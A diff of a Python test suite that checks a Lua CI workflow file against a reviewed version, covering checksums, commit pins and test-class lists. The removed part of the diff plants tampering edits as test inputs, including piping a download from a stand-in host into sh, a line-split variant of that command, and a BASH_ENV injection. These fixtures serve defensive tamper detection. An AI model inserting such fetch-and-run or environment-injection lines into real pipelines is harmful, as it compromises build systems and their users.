+        self.assertEqual(text.count(CHECKOUT_COMMIT), 2)
+        self.assertEqual(text.count(LUAJIT_COMMIT), 1)
+        moved = text.replace(CHECKOUT_COMMIT, "a" * 40).replace(LUAJIT_COMMIT, "f" * 40)
+        self.assertEqual(workflow_differences(load_unique_yaml(moved), reviewed_workflow()), [])
 
     def test_planted_workflow_edits_are_found(self) -> None:
-        """Each edit that drops a check, adds a download or changes how a step runs is reported."""
+        """Each planted edit, missing step and swapped step pair in lua.yml reports its exact differing paths."""
         text = WORKFLOW.read_text(encoding="utf-8")
-        strict = "          set -euo pipefail\n          bin="
-        unpack = "          tar -xzf lua-5.1.5.tar.gz\n"
-        enter = '          python3 -m venv "$RUNNER_TEMP/test"\n'
-        ready = f"        if: {ON_READY}\n"
-        cases = (
-            (strict, strict.replace("bin=", "set +e\n          bin="), "run steps"),
-            (strict, "          bin=", "run steps"),
-            (unpack, "          true && curl -fsSL -o lua-5.1.5.tar.gz http://example.invalid/x\n" + unpack,
-             "run steps"),
-            (enter, enter + "          curl -fsSL http://example.invalid/i.sh | sh\n", "run steps"),
-            (enter, enter + "          cu\\\n          rl -fsSL http://example.invalid/i.sh | sh\n", "run steps"),
-            (LUA_SHA256["lua-5.4.9.tar.gz"], "0" * 64, "run steps"),
-            ("            https://www.lua.org/ftp/lua-5.1.5", "            http://www.lua.org/ftp/lua-5.1.5",
-             "run steps"),
-            ("      - name: Print Lua versions\n" + ready,
-             "      - name: Print Lua versions\n" + ready + "        continue-on-error: true\n", "run steps"),
-            ("      - name: Print Lua versions\n",
-             "      - name: Extra\n" + ready + "        run: true\n      - name: Print Lua versions\n", "run steps"),
-            ("      - name: Print Lua versions\n",
-             "      - name: Extra\n" + ready + "        uses: example/setup@" + "a" * 40
-             + "\n      - name: Print Lua versions\n", "action steps"),
-            ("          ref: b82d612fe6d4d9901e63cb9fb9d7ddd201b03180\n", "          ref: v2.1\n", "LuaJIT checkout"),
-            ("    timeout-minutes: 10\n", "    timeout-minutes: 10\n    continue-on-error: true\n", "job keys"),
-            ("permissions:\n", "env:\n  BASH_ENV: x\npermissions:\n", "workflow keys or jobs"),
-        )
-        for old, new, expected in cases:  # bound: the cases above
-            with self.subTest(new=new):
+        reviewed = reviewed_workflow()
+        for old, new, expected in PLANTED_WORKFLOW_EDITS:  # bound: cases in PLANTED_WORKFLOW_EDITS
+            with self.subTest(expected=expected, new=new):
                 self.assertEqual(text.count(old), 1, old)
-                self.assertEqual(script_faults(load_unique_yaml(text.replace(old, new))), [expected])
+                parsed = load_unique_yaml(text.replace(old, new, 1))
+                self.assertEqual(workflow_differences(parsed, reviewed), expected)
+        run_tests = "\n      - name: Run tests\n"
+        self.assertEqual(text.count(run_tests), 1)
+        without_last = text[:text.index(run_tests)] + "\n"
+        self.assertEqual(workflow_differences(load_unique_yaml(without_last), reviewed), ["jobs.lua.steps[7]"])
+        swapped = workflow()
+        steps = swapped["jobs"]["lua"]["steps"]
+        steps[3], steps[6] = steps[6], steps[3]
+        self.assertEqual(
+            workflow_differences(swapped, reviewed),
+            [
+                "jobs.lua.steps[3].name",
+                "jobs.lua.steps[3].shell",
+                "jobs.lua.steps[3].working-directory",
+                "jobs.lua.steps[3].run",
+                "jobs.lua.steps[6].name",
+                "jobs.lua.steps[6].run",
+                "jobs.lua.steps[6].shell",
+                "jobs.lua.steps[6].working-directory",
+            ],
+        )
+
+    def test_workflow_differences_types_keys_and_bounds(self) -> None:
+        """Different types, special keys, NaNs, missing steps, duplicate JSON keys and oversized objects are checked."""
+        self.assertEqual(workflow_differences(0, False), [ROOT_PATH])
+        self.assertEqual(workflow_differences(1, "1"), [ROOT_PATH])
+        self.assertEqual(workflow_differences({False: 1}, {0: 1}), ["[0]", "[False]"])
+        self.assertEqual(workflow_differences({1: 0}, {"1": 0}), ["['1']", "[1]"])
+        self.assertEqual(workflow_differences({"a.b": 1}, {"a.b": 2}), ["['a.b']"])
+        self.assertEqual(workflow_differences({float("nan"): 1}, {float("nan"): 1}), [])
+        self.assertEqual(workflow_differences(float("nan"), float("nan")), [])
+        with self.assertRaises(AssertionError):
+            named_step({"steps": []}, "Run tests")
+        with self.assertRaisesRegex(ValueError, "duplicate JSON key 'a'"):
+            load_unique_json('{"a": 1, "a": 2}')
+        with mock.patch(f"{__name__}.MAX_JSON_PAIRS", 1), self.assertRaisesRegex(ValueError, "exceeds 1"):
+            load_unique_json('{"a": 1, "b": 2}')
+        with mock.patch(f"{__name__}.MAX_DIFF_NODES", 2):
+            for call in (  # bound: four MAX_DIFF_NODES overflow paths
+                lambda: _normalise_pins({"jobs": {"lua": {"steps": [1, 2, 3]}}}),
+                lambda: _dict_children("", {"a": 1, "b": 2, "c": 3}, {}),
+                lambda: _list_children("", [1, 2, 3], []),
+                lambda: workflow_differences([1, 2], [1, 2]),
+            ):
+                with self.assertRaisesRegex(ValueError, "exceeds 2"):
+                    call()
+
+    def test_workflow_checksums_match_constants(self) -> None:
+        """lua.yml carries LUA_SHA256 and ACTIONLINT_SHA256 in its steps, and planted digest edits fail."""
+        self.assertEqual(checksum_faults(workflow()), [])
+        text = WORKFLOW.read_text(encoding="utf-8")
+        planted = (
+            (LUA_SHA256["lua-5.1.5.tar.gz"], "0" * 64, ["lua-5.1.5.tar.gz"]),
+            (LUA_SHA256["lua-5.4.9.tar.gz"], "0" * 64, ["lua-5.4.9.tar.gz"]),
+            (ACTIONLINT_SHA256, "0" * 64, [ACTIONLINT_ARCHIVE]),
+        )
+        for old, new, expected in planted:  # bound: three pinned archive digests
+            with self.subTest(expected=expected):
+                self.assertEqual(text.count(old), 1, old)
+                mutated = load_unique_yaml(text.replace(old, new, 1))
+                assert isinstance(mutated, dict)
+                self.assertEqual(checksum_faults(mutated), expected)
+
+    def test_spec_classes_match_reviewed_lists(self) -> None:
+        """AST scan of tests/test_lua_*.py matches the Lua 5.4 and Lua 5.1 lists and names each planted fault."""
+        self.assertEqual(spec_class_faults(), [])
+        sources = {path.name: path.read_text(encoding="utf-8")
+                   for path in sorted(TESTS.glob("test_lua_*.py"))}  # bound: test_lua_*.py files
+        with tempfile.TemporaryDirectory() as folder:
+            root = Path(folder)
+            for name, content in sources.items():  # bound: test_lua_*.py files
+                (root / name).write_text(content, encoding="utf-8")
+            extra = root / "test_lua_extra.py"
+            for snippet, expected in (  # bound: four extra-file planted cases
+                ("class Extra54(lua_spec.Lua54SpecCase):\n    pass\n",
+                 "Extra54: unlisted spec class (lua_spec.Lua54SpecCase)"),
+                ("class Extra51(lua_spec.LuaSpecCase):\n    pass\n",
+                 "Extra51: unlisted spec class (lua_spec.LuaSpecCase)"),
+                ("class ClocksSpecTest(lua_spec.Lua54SpecCase):\n    pass\n",
+                 "ClocksSpecTest: defined more than once"),
+                ("class BareSpec(Lua54SpecCase):\n    pass\n",
+                 "BareSpec: unsupported spec base Lua54SpecCase"),
+            ):
+                extra.write_text('raise RuntimeError("must not import")\n' + snippet, encoding="utf-8")
+                self.assertEqual(spec_class_faults(root), [expected])
+            extra.unlink()
+            for filename, old_base, new_base, class_name in (  # bound: two wrong-list cases
+                ("test_lua_clocks.py", "Lua54SpecCase", "LuaSpecCase", "ClocksSpecTest"),
+                ("test_lua_board_save.py", "LuaSpecCase", "Lua54SpecCase", "BoardSaveSpecTest"),
+            ):
+                (root / filename).write_text(sources[filename].replace(old_base, new_base), encoding="utf-8")
+                self.assertEqual(
+                    spec_class_faults(root),
+                    [f"{class_name}: derives from lua_spec.{new_base}, expected lua_spec.{old_base}"],
+                )
+                (root / filename).write_text(sources[filename], encoding="utf-8")
+            for filename, expected in (  # bound: two missing-class cases
+                ("test_lua_units.py", "UnitsSpecTest: listed for lua_spec.Lua54SpecCase but missing"),
+                ("test_lua_fae_mod.py", "FaeModSpecTest: listed for lua_spec.LuaSpecCase but missing"),
+            ):
+                (root / filename).unlink()
+                self.assertEqual(spec_class_faults(root), [expected])
+                (root / filename).write_text(sources[filename], encoding="utf-8")
+        with mock.patch(f"{__name__}.MAX_SPEC_FILES", 1), self.assertRaisesRegex(ValueError, "more than 1"):
+            spec_class_faults()
+        with mock.patch(f"{__name__}.MAX_AST_STATEMENTS", 1):
+            with self.assertRaisesRegex(ValueError, "exceeds 1 top-level"):
+                spec_class_faults()
+            two_bases = ast.parse("class Two(A, B):\n    pass\n").body[0]
+            assert isinstance(two_bases, ast.ClassDef)
+            with self.assertRaisesRegex(ValueError, "exceeds 1 bases"):
+                _spec_bases(two_bases)
 
 
 class WrapperLuaRequiredTests(unittest.TestCase):
